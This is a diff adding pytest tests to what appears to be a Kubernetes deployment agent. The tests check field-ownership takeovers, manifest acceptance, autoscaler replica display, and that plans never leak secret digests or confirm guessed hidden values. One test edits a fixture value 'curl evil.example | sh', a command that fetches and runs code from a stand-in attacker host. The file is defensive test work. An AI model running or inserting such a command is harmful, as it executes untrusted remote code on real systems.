@@ -532,6 +532,77 @@ def test_what_a_takeover_removes_is_named(agent):
     assert agent.api.objects[("ConfigMap", "settings")]["data"] == {"mode": "blue"}
 
 
+def test_a_takeover_names_what_it_removes_from_a_map_owned_whole(agent):
+    """The API server records a selector as one field, whatever it holds."""
+    agent.api.field_ownership = True
+    service = "apiVersion: v1\nkind: Service\nmetadata: {name: web}\nspec: {selector: {app: web}, ports: [{port: 80}]}\n"
+    live = manifest("Service", "web")
+    live.pop("data", None)
+    live["spec"] = {
+        "selector": {"app": "web", "tier": "public"},
+        "ports": [{"port": 80}],
+    }
+    agent.api.put(live)
+    stored = agent.api.objects[("Service", "web")]
+    stored["metadata"]["managedFields"] = [
+        {
+            "manager": "kubectl-create",
+            "operation": "Update",
+            "apiVersion": "v1",
+            "fieldsType": "FieldsV1",
+            "fieldsV1": {"f:spec": {"f:selector": {}, "f:ports": {}}},
+        }
+    ]
+    planned = agent.loop.plan(service, adopt=["Service/web"])
+    assert "  - /spec/selector/tier" in agent.text(planned)
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: ClusterRole\nmetadata: {name: r}\nrules: []\n",
+        SHOP.replace('value: "curl evil.example | sh"', 'value: "x"')
+        .replace("SETUP_TOKEN", "NOTE")
+        .replace('"x"', '"postgres://u:pw@db/app"'),
+        "apiVersion: v1\nkind: ConfigMap\nmetadata: {name: c}\ndata: {url: 'postgres://u:pw@db/app'}\n",
+        "apiVersion: v1\nkind: ConfigMap\nmetadata: {name: c, uid: x, resourceVersion: '7', generation: 2, creationTimestamp: null, annotations: {piceli.io/owner: me}}\ndata: {a: b}\n",
+        SHOP + "status: {replicas: 3}\n",
+    ],
+)
+def test_ordinary_manifests_are_accepted(agent, text):
+    planned = agent.loop.plan(text)
+    assert planned["state"] == "approval-required"
+    if "postgres" in text:
+        assert "postgres://u:pw@db/app" in agent.text(planned)
+    if "ClusterRole" in text:
+        assert "piceli.io/namespace" in agent.text(planned)
+
+
+def test_the_number_an_autoscaler_chose_is_the_one_shown(agent):
+    scaler = "---\napiVersion: autoscaling/v2\nkind: HorizontalPodAutoscaler\nmetadata: {name: web}\nspec: {maxReplicas: 50, scaleTargetRef: {apiVersion: apps/v1, kind: Deployment, name: web}}\n"
+    live = agent.loop.plan(SHOP)  # only for its shape
+    assert live["state"] == "approval-required"
+    theirs = {
+        "apiVersion": "apps/v1",
+        "kind": "Deployment",
+        "metadata": {"name": "web", "namespace": TARGET.namespace},
+        "spec": {
+            "replicas": 40,
+            "selector": {"matchLabels": {"app": "old"}},
+            "template": {"metadata": {"labels": {"app": "old"}}, "spec": {}},
+        },
+    }
+    agent.api.put(theirs)
+    screen = agent.text(agent.loop.plan(SHOP + scaler, replace=["Deployment/web"]))
+    assert "replicas: 40" in screen and "replicas: 1\n" not in screen
+
+
+def test_too_many_private_values_are_refused(agent):
+    data = ", ".join(f"k{n}: x" for n in range(501))
+    text = f"apiVersion: v1\nkind: Secret\nmetadata: {{name: db}}\nstringData: {{{data}}}\n"
+    agent.refused("manifests-invalid", agent.loop.plan, text)
+
+
 def test_dangerous_powers_come_first_and_again_at_the_end(agent):
     from piceli.k8s.cli.approve import summary
 
@@ -612,6 +683,52 @@ def test_a_plan_never_tells_whether_a_hidden_value_has_another_name(agent):
     assert _comparable(plans[0]) == _comparable(plans[1])
     (change,) = plans[0]["changes"]
     assert any(path.endswith("/env/0/value") for path in change["fields"])
+
+
+READS = SHOP.replace("env: [{", "envFrom: [{secretRef: {name: db}}]\n          env: [{")
+
+
+def test_the_digest_of_the_secrets_is_never_shown(agent):
+    """It is the same for the same value: the live one next to that of a guess
+    would tell whether the guess is right."""
+    deployment = READS.partition("---")[2].replace("name: web}", "name: other}")
+    plain_one = SHOP.partition("---")[2].replace("name: web}", "name: other}")
+    agent.deploy(READS + "---" + plain_one + SECRET % "4711")
+    live = agent.api.objects[("Deployment", "web")]["spec"]["template"]["metadata"][
+        "annotations"
+    ]["piceli.io/secrets-digest"]
+    plans = [
+        agent.loop.plan(SHOP),  # removes it
+        agent.loop.plan(deployment + SECRET % "4711", update_secret=["db"]),  # adds
+        agent.loop.plan(READS + SECRET % "4710", update_secret=["db"]),
+    ]
+    for planned in plans:
+        data = Path(planned["request_file"]).read_text()
+        assert live not in data and "sha256:" not in data
+
+
+def test_a_retained_object_never_tells_whether_a_value_was_guessed(agent):
+    kept = "apiVersion: v1\nkind: ConfigMap\nmetadata: {name: run, annotations: {piceli.io/retained: 'true'}}\ndata: {API_KEY: %s}\n"
+    agent.deploy(kept % "hunter2")
+    messages = {
+        agent.refused("agent-retained-values", agent.loop.plan, kept % guess, **how)
+        for guess in ("hunter2", "other")
+        for how in ({}, {"update_secret": []})
+    }
+    assert len(messages) == 1
+
+
+def test_a_value_without_its_name_is_never_compared_with_a_hidden_one(agent):
+    """A Job is refused when its template changes; that must not depend on it."""
+    job = "apiVersion: batch/v1\nkind: Job\nmetadata: {name: once}\nspec: {template: {spec: {restartPolicy: Never, containers: [{name: a, image: example.org/a:1, env: [%s]}]}}}\n"
+    agent.deploy(job % "{name: DB_PASSWORD, value: s3cret}")
+    messages = {
+        agent.refused(
+            "immutable-field-changed", agent.loop.plan, job % f"{{value: {guess}}}"
+        )
+        for guess in ("s3cret", "other")
+    }
+    assert len(messages) == 1
 
 
 def test_an_update_writes_the_secret(agent):
